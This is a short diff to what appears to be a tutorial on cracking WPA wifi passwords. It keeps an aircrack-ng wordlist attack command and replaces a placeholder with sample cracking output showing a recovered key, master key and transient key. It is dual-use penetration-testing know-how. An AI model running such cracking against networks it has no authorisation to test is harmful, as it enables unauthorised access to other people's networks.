@@ -133,8 +133,25 @@ Then run aircrack-ng to crack the pre-shared key with the following command:
     # aircrack-ng <capture output file> -w rockyou.txt (or another wordlist)
 
 This should generate output similar to the following:
+    
+                                 Aircrack-ng 1.2 rc4
 
-    sample output
+      [00:00:00] 232/233 keys tested (1992.58 k/s)
+
+      Time left: 0 seconds                                      99.57%
+
+                           KEY FOUND! [ biscotte ]
+
+
+      Master Key     : CD D7 9A 5A CF B0 70 C7 E9 D1 02 3B 87 02 85 D6
+                       39 E4 30 B3 2F 31 AA 37 AC 82 5A 55 B5 55 24 EE
+
+      Transient Key  : 33 55 0B FC 4F 24 84 F4 9A 38 B3 D0 89 83 D2 49
+                       73 F9 DE 89 67 A6 6D 2B 8E 46 2C 07 47 6A CE 08
+                       AD FB 65 D6 13 A9 9F 2C 65 E4 A6 08 F2 5A 67 97
+                       D9 6F 76 5B 8C D3 DF 13 2F BC DA 6A 6E D9 62 CD
+
+      EAPOL HMAC     : 28 A8 C8 95 B7 17 E5 72 27 B6 A7 EE E3 E5 34 45
 
 The line with 'KEY FOUND!' shows the pre-shared key.
 
